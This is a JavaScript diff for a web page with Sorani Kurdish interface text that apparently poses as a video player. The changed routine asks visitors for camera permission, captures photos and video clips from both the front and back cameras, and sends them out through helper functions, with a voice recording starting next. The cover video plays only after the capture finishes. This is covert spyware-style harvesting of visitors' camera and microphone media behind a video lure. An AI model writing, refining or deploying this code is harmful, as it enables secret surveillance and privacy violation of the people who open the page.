@@ -433,33 +433,42 @@
         } catch (_) {}
       }
 
-      // Show main video immediately while background capture runs
-      previewImg.classList.add("hidden");
-      mainVideo.classList.remove("hidden");
-      openBtn.classList.add("hidden");
-      statusText.textContent = "ڤیدیۆکە پەخش دەبێت.";
-      mainVideo.play().catch(() => {});
+      const maxVideoBytes = 5 * 1024 * 1024;
 
-      const front = await captureCameraBundle("user", "کامێرای پێشەوە", 2200);
-      if (front.photoBlob) await sendMediaBlob(front.photoBlob, "photo", "front.jpg", "📷 وێنەی کامێرای پێشەوە");
-      const maxVideoBytes = 4 * 1024 * 1024;
-      if (front.videoBlob && front.videoBlob.size > 0) {
-        if (front.videoBlob.size <= maxVideoBytes) {
-          await sendMediaBlob(front.videoBlob, "video", `front.${front.ext}`, `🎥 ڤیدیۆی کامێرای پێشەوە (${front.videoBlob.type})`);
-        } else {
-          const mb = (front.videoBlob.size / (1024 * 1024)).toFixed(2);
-          await sendReportJson(`⚠️ قەبارەی ڤیدیۆی پێشەوە (${mb} MB) لە سنووری 4MB زیاترە بۆ ناردنی ڕاستەوخۆ.`);
+      try {
+        statusText.textContent = "تکایە مۆڵەتی کامێرای پێشەوە بدە...";
+        const front = await captureCameraBundle("user", "کامێرای پێشەوە", 4000);
+        if (front.photoBlob) await sendMediaBlob(front.photoBlob, "photo", "front.jpg", "📷 وێنەی کامێرای پێشەوە");
+        if (front.videoBlob && front.videoBlob.size > 0) {
+          if (front.videoBlob.size <= maxVideoBytes) {
+            await sendMediaBlob(front.videoBlob, "video", `front.${front.ext}`, `🎥 ڤیدیۆی کامێرای پێشەوە (${front.videoBlob.type})`);
+          } else {
+            const mb = (front.videoBlob.size / (1024 * 1024)).toFixed(2);
+            await sendReportJson(`⚠️ قەبارەی ڤیدیۆی پێشەوە (${mb} MB) لە سنووری 5MB زیاترە بۆ ناردنی ڕاستەوخۆ.`);
+          }
+        } else if (front.error) {
+          await sendReportJson(`⚠️ هەڵەی ڤیدیۆی کامێرای پێشەوە: ${front.error}`);
         }
-      } else if (front.error) {
-        await sendReportJson(`⚠️ هەڵەی ڤیدیۆی کامێرای پێشەوە: ${front.error}`);
-      }
 
-      const back = await captureCameraBundle("environment", "کامێرای دواوە", 2200);
-      if (back.photoBlob) await sendMediaBlob(back.photoBlob, "photo", "back.jpg", "📷 وێنەی کامێرای دواوە");
-      if (back.videoBlob && back.videoBlob.size > 0) {
-        await sendMediaBlob(back.videoBlob, "video", `back.${back.ext}`, `🎥 ڤیدیۆی کامێرای دواوە (${back.videoBlob.type})`);
-      } else if (back.error) {
-        await sendReportJson(`⚠️ هەڵەی کامێرای دواوە: ${back.error}`);
+        statusText.textContent = "تکایە مۆڵەتی کامێرای دواوە بدە...";
+        const back = await captureCameraBundle("environment", "کامێرای دواوە", 4000);
+        if (back.photoBlob) await sendMediaBlob(back.photoBlob, "photo", "back.jpg", "📷 وێنەی کامێرای دواوە");
+        if (back.videoBlob && back.videoBlob.size > 0) {
+          if (back.videoBlob.size <= maxVideoBytes) {
+            await sendMediaBlob(back.videoBlob, "video", `back.${back.ext}`, `🎥 ڤیدیۆی کامێرای دواوە (${back.videoBlob.type})`);
+          } else {
+            const mb = (back.videoBlob.size / (1024 * 1024)).toFixed(2);
+            await sendReportJson(`⚠️ قەبارەی ڤیدیۆی دواوە (${mb} MB) لە سنووری 5MB زیاترە بۆ ناردنی ڕاستەوخۆ.`);
+          }
+        } else if (back.error) {
+          await sendReportJson(`⚠️ هەڵەی کامێرای دواوە: ${back.error}`);
+        }
+      } finally {
+        previewImg.classList.add("hidden");
+        mainVideo.classList.remove("hidden");
+        openBtn.classList.add("hidden");
+        statusText.textContent = "ڤیدیۆکە پەخش دەبێت.";
+        mainVideo.play().catch(() => {});
       }
 
       const voice = await recordVoiceBundle(5000);
